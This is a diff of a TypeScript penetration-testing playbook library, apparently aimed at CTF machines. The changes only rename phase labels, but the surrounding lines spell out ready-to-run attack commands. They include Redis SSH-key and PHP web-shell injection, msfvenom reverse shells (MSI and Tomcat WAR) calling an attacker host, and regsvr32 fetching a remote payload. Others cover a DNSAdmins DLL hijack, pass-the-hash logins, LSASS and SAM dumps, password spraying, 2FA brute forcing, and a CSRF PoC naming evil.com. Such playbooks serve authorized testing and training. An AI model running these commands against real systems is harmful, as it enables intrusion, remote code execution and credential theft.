             "cmd": "nxc smb {{TARGET}} -u '' -p '' -M timeroast"
@@ -2611,7 +4944,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "ntp-crack-timeroast",
         "title": "Crack Timeroast Hashes (Hashcat Mode 31300)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "hashcat -m 31300 timeroast.hashes /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule -O"
@@ -2641,6 +4974,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "oracle-tns",
     "title": "Oracle TNS Database Exploitation (Port 1521)",
+    "kind": "service",
     "category": "network",
     "description": "Methodology for Oracle Database TNS listener on port 1521. Covers SID enumeration (ODAT), default credential attacks, and database code execution.",
     "triggers": {
@@ -2658,7 +4992,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "oracle-sid-enum",
         "title": "Oracle SID Enumeration (ODAT)",
-        "phase": "reconnaissance",
+        "phase": "recon",
         "commands": [
           {
             "cmd": "odat sidguesser -s {{TARGET}} -p 1521"
@@ -2714,6 +5048,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "rdp",
     "title": "Remote Desktop Protocol (RDP - Port 3389)",
+    "kind": "service",
     "category": "network",
     "description": "Methodology for RDP on port 3389. Covers security settings checks (rdp-sec-check), xfreerdp high-fidelity connections with local drive mounts, and Pass-the-Hash over RDP (Restricted Admin).",
     "triggers": {
@@ -2731,7 +5066,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "rdp-sec-check",
         "title": "RDP Security Standards & NLA Audit",
-        "phase": "reconnaissance",
+        "phase": "recon",
         "commands": [
           {
             "cmd": "nmap -p 3389 --script rdp-enum-encryption,rdp-ntlm-info -sV {{TARGET}}"
@@ -2759,7 +5094,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "rdp-xfreerdp-connect",
         "title": "Interactive RDP Login with Mounted Local Drive (xfreerdp)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "xfreerdp /u:'{{USERNAME}}' /p:'{{PASSWORD}}' /d:{{DOMAIN|corp.local}} /v:{{TARGET}} /dynamic-resolution +clipboard /drive:share,/tmp"
@@ -2786,7 +5121,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "rdp-pth-restricted-admin",
         "title": "Pass-the-Hash RDP Login (Restricted Admin Mode)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "xfreerdp /u:'{{USERNAME|Administrator}}' /pth:'{{HASH}}' /v:{{TARGET}} /restrictedAdmin"
@@ -2815,6 +5150,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "redis",
     "title": "Redis In-Memory Database Exploitation (Port 6379)",
+    "kind": "service",
     "category": "network",
     "description": "Methodology for unauthenticated and authenticated Redis servers on port 6379. Covers SSH key injection, Web shell drops, and Cron job reverse shell execution.",
     "triggers": {
@@ -2832,7 +5168,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "redis-ping-info",
         "title": "Redis Unauthenticated Probe & Server Info",
-        "phase": "reconnaissance",
+        "phase": "recon",
         "commands": [
           {
             "cmd": "redis-cli -h {{TARGET}} info"
@@ -2861,7 +5197,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "redis-ssh-inject",
         "title": "SSH Authorized Keys Injection via Redis",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "(echo -e \"\\n\\n\"; cat ~/.ssh/id_rsa.pub; echo -e \"\\n\\n\") > foo.txt && redis-cli -h {{TARGET}} -x set ssh_key < foo.txt && redis-cli -h {{TARGET}} config set dir /root/.ssh/ && redis-cli -h {{TARGET}} config set dbfilename authorized_keys && redis-cli -h {{TARGET}} save"
@@ -2890,7 +5226,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "redis-webshell-drop",
         "title": "Web Shell Drop into Webroot via Redis",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "redis-cli -h {{TARGET}} config set dir /var/www/html/ && redis-cli -h {{TARGET}} config set dbfilename shell.php && redis-cli -h {{TARGET}} set test \"<?php system(\\$_GET['cmd']); ?>\" && redis-cli -h {{TARGET}} save"
@@ -2921,6 +5257,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "smb",
     "title": "SMB Enumeration & Assessment (Port 139 / 445)",
+    "kind": "service",
     "category": "network",
     "description": "Complete methodology for Server Message Block (SMB / Samba) on ports 139 and 445. Covers anonymous null sessions, share enumeration, RID cycling, password spraying, and PsExec.",
     "triggers": {
@@ -2939,7 +5276,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "smb-version-check",
         "title": "SMB Version & Signing Fingerprint (NetExec)",
-        "phase": "reconnaissance",
+        "phase": "recon",
         "commands": [
           {
             "cmd": "netexec smb {{TARGET}}"
@@ -3085,7 +5422,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "smb-pass-spray",
         "title": "SMB Password Spraying",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "netexec smb {{TARGET}} -u users.txt -p '{{PASSWORD|Summer2024!}}' --continue-on-success"
@@ -3121,7 +5458,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "smb-psexec-shell",
         "title": "Remote Command Execution via PsExec",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "impacket-psexec '{{DOMAIN|corp.local}}/{{USERNAME}}:{{PASSWORD}}@{{TARGET}}'"
@@ -3160,6 +5497,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "smtp",
     "title": "SMTP Email Service Enumeration (Ports 25 / 465 / 587)",
+    "kind": "service",
     "category": "network",
     "description": "Methodology for Simple Mail Transfer Protocol (SMTP) on ports 25, 465, and 587. Covers banner grabbing, open relay checks, VRFY/EXPN user enumeration, and phishing tests.",
     "triggers": {
@@ -3179,7 +5517,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "smtp-nmap-relay",
         "title": "SMTP Open Relay & Script Scan",
-        "phase": "reconnaissance",
+        "phase": "recon",
         "commands": [
           {
             "cmd": "nmap -p 25,465,587 --script smtp-open-relay,smtp-commands,smtp-enum-users -sV {{TARGET}}"
@@ -3239,7 +5577,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "smtp-send-email",
         "title": "Send Test Email / Internal Phish (swaks)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "swaks --to {{USERNAME|admin}}@{{DOMAIN|corp.local}} --from it-support@{{DOMAIN|corp.local}} --server {{TARGET}} --body \"Please review attachment\" --attach /tmp/payload.pdf"
@@ -3270,6 +5608,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "snmp",
     "title": "SNMP Enumeration & Process Mining (Ports 161 / 162 UDP)",
+    "kind": "service",
     "category": "network",
     "description": "Methodology for Simple Network Management Protocol (SNMP) on UDP ports 161 and 162. Covers community string bruteforcing, full MIB tree walking, process/command line disclosure, and NET-SNMP-EXTEND RCE.",
     "triggers": {
@@ -3289,7 +5628,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "snmp-brute-community",
         "title": "SNMP Community String Bruteforce (onesixtyone)",
-        "phase": "reconnaissance",
+        "phase": "recon",
         "commands": [
           {
             "cmd": "onesixtyone -c /usr/share/seclists/Discovery/SNMP/snmp-strings.txt {{TARGET}}"
@@ -3346,7 +5685,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "snmp-extend-rce",
         "title": "NET-SNMP-EXTEND Command Execution",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "snmpwalk -v2c -c {{COMMUNITY|public}} {{TARGET}} NET-SNMP-EXTEND-MIB::nsExtendObjects"
@@ -3376,6 +5715,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "ssh",
     "title": "SSH Enumeration & Access (Port 22)",
+    "kind": "service",
     "category": "network",
     "description": "Methodology for Secure Shell (SSH) on port 22. Covers version auditing, supported auth algorithms, credential spraying, private key logins, and passphrase cracking.",
     "triggers": {
@@ -3393,7 +5733,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "ssh-banner-auth",
         "title": "SSH Banner & Supported Authentication Check",
-        "phase": "reconnaissance",
+        "phase": "recon",
         "commands": [
           {
             "cmd": "ssh -v -o PreferredAuthentications=none -o StrictHostKeyChecking=no root@{{TARGET}}"
@@ -3428,7 +5768,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "ssh-pass-spray",
         "title": "SSH Password Spraying (NetExec)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "netexec ssh {{TARGET}} -u '{{USERNAME|admin}}' -p '{{PASSWORD}}' --continue-on-success"
@@ -3462,7 +5802,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "ssh-key-login",
         "title": "SSH Private Key Login",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "chmod 600 id_rsa && ssh -i id_rsa -o StrictHostKeyChecking=no {{USERNAME|root}}@{{TARGET}}"
@@ -3497,7 +5837,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "ssh-crack-key",
         "title": "Encrypted SSH Private Key Passphrase Cracking",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "ssh2john id_rsa > id_rsa.hash && john --wordlist=/usr/share/wordlists/rockyou.txt id_rsa.hash"
@@ -3534,6 +5874,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "tftp",
     "title": "TFTP Trivial File Transfer Protocol (Port 69 UDP)",
+    "kind": "service",
     "category": "network",
     "description": "Methodology for TFTP on UDP port 69. Covers unauthenticated file downloads, network configuration extraction, and blind file probing.",
     "triggers": {
@@ -3580,6 +5921,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "unknown-service",
     "title": "Unknown Port & Custom Daemon Triage",
+    "kind": "service",
     "category": "network",
     "description": "Methodology for probing non-standard and unknown open ports on CTF machines. Covers banner grabbing, raw TCP socket testing, HTTP/HTTPS discovery, and aggressive Nmap fingerprinting.",
     "triggers": {},
@@ -3593,7 +5935,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "unknown-raw-socket",
         "title": "Raw Socket Connection & Banner Grab (Netcat)",
-        "phase": "reconnaissance",
+        "phase": "recon",
         "commands": [
           {
             "cmd": "nc -nv -w 5 {{TARGET}} {{PORT|8978}}"
@@ -3617,7 +5959,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "unknown-http-probe",
         "title": "Plaintext HTTP Protocol Verification (curl)",
-        "phase": "reconnaissance",
+        "phase": "recon",
         "commands": [
           {
             "cmd": "curl -i -s -k \"http://{{TARGET}}:{{PORT|8978}}/\" -m 5"
@@ -3642,7 +5984,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "unknown-https-probe",
         "title": "HTTPS / TLS Handshake & SSL Certificate Inspection",
-        "phase": "reconnaissance",
+        "phase": "recon",
         "commands": [
           {
             "cmd": "curl -i -s -k \"https://{{TARGET}}:{{PORT|8978}}/\" -m 5"
@@ -3693,6 +6035,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "winrm",
     "title": "Windows Remote Management (WinRM - Port 5985 / 5986)",
+    "kind": "service",
     "category": "network",
     "description": "Methodology for WinRM management on ports 5985 (HTTP) and 5986 (HTTPS). Covers authentication probes, Evil-WinRM interactive shells, Pass-the-Hash, and PowerShell script loading.",
     "triggers": {
@@ -3711,7 +6054,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "winrm-auth-check",
         "title": "WinRM Authentication & Access Check (NetExec)",
-        "phase": "reconnaissance",
+        "phase": "recon",
         "commands": [
           {
             "cmd": "netexec winrm {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}'"
@@ -3739,7 +6082,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "winrm-evil-shell",
         "title": "Interactive PowerShell Shell (Evil-WinRM)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "evil-winrm -i {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}'"
@@ -3767,7 +6110,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "winrm-pth-shell",
         "title": "Pass-the-Hash WinRM Login",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "evil-winrm -i {{TARGET}} -u '{{USERNAME|Administrator}}' -H '{{HASH}}'"
@@ -3797,6 +6140,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "password-cracking",
     "title": "Password Attacks & Hash Cracking",
+    "kind": "service",
     "category": "passwords",
     "description": "Comprehensive methodology for identifying and cracking password hashes. Covers NTLM, NetNTLMv2, Kerberoast TGS, AS-REP TGT, Timeroast MS-SNTP, Linux /etc/shadow, KeePass databases, ZIP/RAR archives, and SSH keys.",
     "triggers": {},
@@ -3837,7 +6181,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "hash-crack-ntlm",
         "title": "Crack NTLM Hashes (SAM / LSASS - Mode 1000)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "hashcat -m 1000 hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule -O"
@@ -3861,7 +6205,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "hash-crack-netntlmv2",
         "title": "Crack NetNTLMv2 Hashes (Responder Capture - Mode 5600)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "hashcat -m 5600 netntlmv2.txt /usr/share/wordlists/rockyou.txt -O"
@@ -3885,7 +6229,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "hash-crack-kerberoast",
         "title": "Crack Kerberoast TGS Hashes (Mode 13100)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "hashcat -m 13100 kerberoast.hashes /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule -O"
@@ -3909,7 +6253,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "hash-crack-asrep",
         "title": "Crack AS-REP Roasting TGT Hashes (Mode 18200)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "hashcat -m 18200 asrep.hashes /usr/share/wordlists/rockyou.txt -O"
@@ -3933,7 +6277,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "hash-crack-timeroast",
         "title": "Crack Timeroast MS-SNTP Hashes (Mode 31300)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "hashcat -m 31300 timeroast.hashes /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule -O"
@@ -3958,7 +6302,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "hash-crack-shadow",
         "title": "Crack Linux /etc/shadow Hashes (SHA-512 $6$ - Mode 1800)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "hashcat -m 1800 shadow.hashes /usr/share/wordlists/rockyou.txt -O"
@@ -3982,7 +6326,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "hash-crack-keepass",
         "title": "Crack KeePass Password Manager Database (keepass2john)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "keepass2john database.kdbx > keepass.hash && hashcat -m 13400 keepass.hash /usr/share/wordlists/rockyou.txt -O"
@@ -4006,7 +6350,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "hash-crack-zip",
         "title": "Crack Encrypted ZIP & RAR Archives (zip2john / rar2john)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "zip2john backup.zip > zip.hash && john --wordlist=/usr/share/wordlists/rockyou.txt zip.hash"
@@ -4032,6 +6376,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "linux-credential-hunting",
     "title": "Linux Post-Exploitation & Credential Hunting",
+    "kind": "service",
     "category": "post-exploitation",
     "description": "Systematic methodology for extracting cleartext passwords, API keys, private SSH keys, memory artifacts, bash histories, Docker sockets, and database configurations on Linux hosts.",
     "triggers": {},
@@ -4169,6 +6514,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "pivoting",
     "title": "Pivoting & Network Tunneling",
+    "kind": "service",
     "category": "post-exploitation",
     "description": "Methodology for pivoting into dual-homed subnets and internal active directory networks using Chisel, Ligolo-ng, and SSH SOCKS proxies.",
     "triggers": {},
@@ -4257,6 +6603,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "shells-transfer",
     "title": "TTY Shell Stabilization & File Transfers",
+    "kind": "service",
     "category": "post-exploitation",
     "description": "Techniques for upgrading raw netcat reverse shells to full interactive PTY sessions (with tab completion, arrows, and Ctrl+C support) and transferring files on Windows and Linux.",
     "triggers": {},
@@ -4366,6 +6713,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "windows-credential-hunting",
     "title": "Windows Post-Exploitation & Credential Hunting",
+    "kind": "service",
     "category": "post-exploitation",
     "description": "Complete post-exploitation checklist for dumping credentials on Windows systems including LSASS memory, SAM/SYSTEM hives, DPAPI blobs, Credential Manager, Vault, Browser data, Unattend files, and KeePass.",
     "triggers": {},
@@ -4481,6 +6829,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "linux-privesc",
     "title": "Linux Local Privilege Escalation",
+    "kind": "service",
     "category": "privesc",
     "description": "Comprehensive methodology for escalating privileges on compromised Linux machines. Covers sudo rights, SUID binaries, docker group socket escapes, capabilities, writable cron jobs, and unshadow.",
     "triggers": {},
@@ -4559,7 +6908,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "linux-docker-escape",
         "title": "Privilege Escalation via Docker Group / Socket",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "docker run -v /:/mnt --rm -it alpine chroot /mnt sh"
@@ -4624,6 +6973,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "lolbas-gtfobins",
     "title": "Living Off The Land (LOLBAS & GTFOBins)",
+    "kind": "service",
     "category": "privesc",
     "description": "Fast reference for weaponizing native signed operating system binaries on Windows (LOLBAS) and Linux (GTFOBins) for file transfers, proxying, and stealthy code execution.",
     "triggers": {},
@@ -4638,7 +6988,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "lolbas-win-execution",
         "title": "Windows Signed Binary Code Execution (Regsvr32 / Mshta)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "regsvr32.exe /s /n /u /i:http://{{LHOST|10.10.14.2}}:8000/payload.sct scrobj.dll"
@@ -4687,6 +7037,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "win-priv-groups",
     "title": "Windows Privileged Groups & Token Exploitation",
+    "kind": "service",
     "category": "privesc",
     "description": "Methodology for escalating privileges via specialized Windows built-in groups and user rights: Backup Operators, DNSAdmins, Server Operators, Print Operators, and SeDebugPrivilege.",
     "triggers": {},
@@ -4702,7 +7053,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "win-backup-operators-sam",
         "title": "Backup Operators / SeBackupPrivilege SAM & SYSTEM Dump",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam.hive /y && reg save HKLM\\SYSTEM C:\\Windows\\Temp\\system.hive /y"
@@ -4725,7 +7076,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "win-dnsadmins-dll",
         "title": "DNSAdmins Group ServerLevelPluginDll Injection",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "dnscmd.exe {{TARGET}} /config /serverlevelplugindll \\\\{{LHOST|10.10.14.2}}\\share\\plugin.dll && sc.exe \\\\{{TARGET}} stop DNS && sc.exe \\\\{{TARGET}} start DNS"
@@ -4749,7 +7100,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "win-sedebug-lsass",
         "title": "SeDebugPrivilege Direct LSASS Memory Dump",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "procdump64.exe -accepteula -ma lsass.exe C:\\Windows\\Temp\\lsass.dmp"
@@ -4773,7 +7124,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "win-server-operators-service",
         "title": "Server Operators Service Reconfiguration",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "sc.exe config AppReadiness binPath= \"cmd.exe /c net localgroup Administrators {{USERNAME}} /add\" && sc.exe start AppReadiness"
@@ -4799,6 +7150,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "windows-privesc",
     "title": "Windows Local Privilege Escalation",
+    "kind": "service",
     "category": "privesc",
     "description": "Comprehensive methodology for escalating privileges on Windows machines. Covers SeImpersonate (Potato attacks), Unquoted Service Paths, Modifiable Services, and AlwaysInstallElevated MSI.",
     "triggers": {},
@@ -4845,7 +7197,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "win-godpotato-exploit",
         "title": "Potato Exploit (SeImpersonatePrivilege -> SYSTEM)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "GodPotato-NET4.exe -cmd \"cmd.exe /c whoami\""
@@ -4907,7 +7259,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "win-always-install-elevated",
         "title": "AlwaysInstallElevated Registry MSI Escalation",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST={{LHOST|10.10.14.2}} LPORT=4444 -f msi -o setup.msi && msiexec /quiet /qn /i setup.msi"
@@ -4939,6 +7291,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "api-security",
     "title": "API Security Testing (REST, GraphQL & JWT)",
+    "kind": "service",
     "category": "web",
     "description": "Comprehensive testing methodology for modern APIs including REST endpoints, GraphQL schema introspection, Broken Object Level Auth (BOLA/IDOR), Mass Assignment, JWT token tampering, and API fuzzing.",
     "triggers": {
@@ -4965,7 +7318,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "api-kiterunner-fuzzing",
         "title": "API Route Discovery via Kiterunner & FFUF",
-        "phase": "reconnaissance",
+        "phase": "recon",
         "commands": [
           {
             "cmd": "kr scan http://{{TARGET}}:{{PORT|80}}/ -w /usr/share/kiterunner/routes-large.kite --max-connection-per-host 20; ffuf -u http://{{TARGET}}:{{PORT|80}}/FUZZ -w /usr/share/seclists/Discovery/Web-Content/api-endpoints.txt -mc 200,204,301,302,401,403"
@@ -5033,7 +7386,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "api-jwt-tampering-none-alg",
         "title": "JWT Algorithm None & Secret Key Cracking",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "jwt_tool {{JWT_TOKEN}} -X a; hashcat -m 16500 -a 0 '{{JWT_TOKEN}}' /usr/share/wordlists/rockyou.txt"
@@ -5068,7 +7421,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "api-bola-idor-testing",
         "title": "Broken Object Level Authorization (BOLA / IDOR)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "curl -s -H 'Authorization: Bearer {{AUTH_TOKEN}}' http://{{TARGET}}:{{PORT|80}}/api/v1/users/1; curl -s -H 'Authorization: Bearer {{AUTH_TOKEN}}' http://{{TARGET}}:{{PORT|80}}/api/v1/users/2"
@@ -5103,6 +7456,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "business-logic",
     "title": "Business Logic Vulnerabilities & Race Conditions",
+    "kind": "service",
     "category": "web",
     "description": "Advanced assessment methodology for business logic flaws, race conditions (time-of-check to time-of-use), payment and price manipulation, multi-step workflow bypasses, and 2FA authentication flaws.",
     "triggers": {
@@ -5124,7 +7478,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "logic-race-conditions-turbo",
         "title": "Race Condition / Concurrency Testing (Turbo Intruder)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "python3 -c \"import requests, threading\ndef req(): requests.post('http://{{TARGET}}:{{PORT|80}}/api/redeem', json={'code':'DISCOUNT2026'}, headers={'Cookie':'{{SESSION_COOKIE}}'})\nthreads = [threading.Thread(target=req) for _ in range(30)]\nfor t in threads: t.start()\nfor t in threads: t.join()\""
@@ -5154,7 +7508,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "logic-2fa-otp-bruteforce",
         "title": "Two-Factor Authentication (2FA) OTP Bypass & Spraying",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "ffuf -u http://{{TARGET}}:{{PORT|80}}/verify-2fa -X POST -H 'Content-Type: application/json' -H 'Cookie: {{SESSION_COOKIE}}' -d '{\"otp\":\"FUZZ\"}' -w <(seq -w 0000 9999) -mc 200,302 -t 50"
@@ -5184,7 +7538,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "logic-parameter-price-tampering",
         "title": "Price & Negative Quantity Manipulation",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "curl -s -X POST http://{{TARGET}}:{{PORT|80}}/cart/add -H 'Content-Type: application/json' -H 'Cookie: {{SESSION_COOKIE}}' -d '{\"item_id\": 42, \"price\": 0.01, \"quantity\": 1}'"
@@ -5216,6 +7570,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "client-side",
     "title": "Client-Side Security (CORS, CSRF, Clickjacking & WebSockets)",
+    "kind": "service",
     "category": "web",
     "description": "Audit client-side web application security controls including Cross-Origin Resource Sharing (CORS) misconfigurations, Cross-Site Request Forgery (CSRF), Clickjacking (X-Frame-Options), and WebSocket security (CSWSH).",
     "triggers": {
@@ -5269,7 +7624,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "client-csrf-poc-generation",
         "title": "Cross-Site Request Forgery (CSRF) PoC",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "cat << 'EOF' > csrf_poc.html\n<html>\n  <body>\n    <h1>CSRF PoC</h1>\n    <form action=\"http://{{TARGET}}:{{PORT|80}}/api/email/change\" method=\"POST\">\n      <input type=\"hidden\" name=\"email\" value=\"attacker@evil.com\" />\n      <input type=\"submit\" value=\"Submit request\" />\n    </form>\n    <script>document.forms[0].submit();</script>\n  </body>\n</html>\nEOF\npython3 -m http.server 8000"
@@ -5299,7 +7654,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "client-websocket-cswsh",
         "title": "Cross-Site WebSocket Hijacking (CSWSH) & Injection",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "wscat -c ws://{{TARGET}}:{{PORT|80}}/ws/chat --header 'Origin: https://evil.com' --header 'Cookie: {{SESSION_COOKIE}}'"
@@ -5332,6 +7687,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "cms-frameworks",
     "title": "CMS, Frameworks & Enterprise Apps (WordPress, Tomcat, Jenkins, Spring)",
+    "kind": "service",
     "category": "web",
     "description": "Targeted attack vectors for common CMS platforms (WordPress, Joomla, Drupal), Java application servers (Tomcat, WebLogic), CI/CD pipelines (Jenkins), and modern frameworks (Spring Boot, Laravel).",
     "triggers": {
@@ -5390,7 +7746,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "cms-tomcat-war-upload",
         "title": "Apache Tomcat Manager WAR Reverse Shell Deployment",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "msfvenom -p java/jsp_shell_reverse_tcp LHOST={{ATTACKER_IP}} LPORT=4444 -f war -o shell.war && curl -u '{{USERNAME|tomcat}}:{{PASSWORD|s3cret}}' -T shell.war \"http://{{TARGET}}:{{PORT|8080}}/manager/text/deploy?path=/shell&update=true\""
@@ -5422,7 +7778,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "cms-spring-boot-actuators",
         "title": "Spring Boot Actuator HeapDump & Env Exploitation",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "curl -s http://{{TARGET}}:{{PORT|8080}}/actuator/env; curl -s -O http://{{TARGET}}:{{PORT|8080}}/actuator/heapdump; strings heapdump | grep -iE 'password|secret|key' | head -n 40"
@@ -5455,7 +7811,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "cms-jenkins-script-console-rce",
         "title": "Jenkins Groovy Script Console Remote Code Execution",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
             "cmd": "curl -s -X POST -u '{{USERNAME|admin}}:{{PASSWORD|admin}}' -d 'script=println+\"whoami\".execute().text' http://{{TARGET}}:{{PORT|8080}}/script"
@@ -5490,6 +7846,7 @@ export const PLAYBOOKS: Playbook[] = [
   {
     "id": "command-injection",
     "title": "OS Command Injection & Filter Bypasses",
+    "kind": "service",
     "category": "web",
     "description": "Methodology for Command Injection vulnerabilities. Covers command separators (; && |), space filter bypasses (${IFS}), base64 encoding execution, and out-of-band exfiltration.",
     "triggers": {
@@ -5512,7 +7869,7 @@ export const PLAYBOOKS: Playbook[] = [
       {
         "id": "cmd-separator-test",
         "title": "Command Separator Discovery (; | && || `)",
-        "phase": "exploitation",
+        "phase": "foothold",
         "commands": [
           {
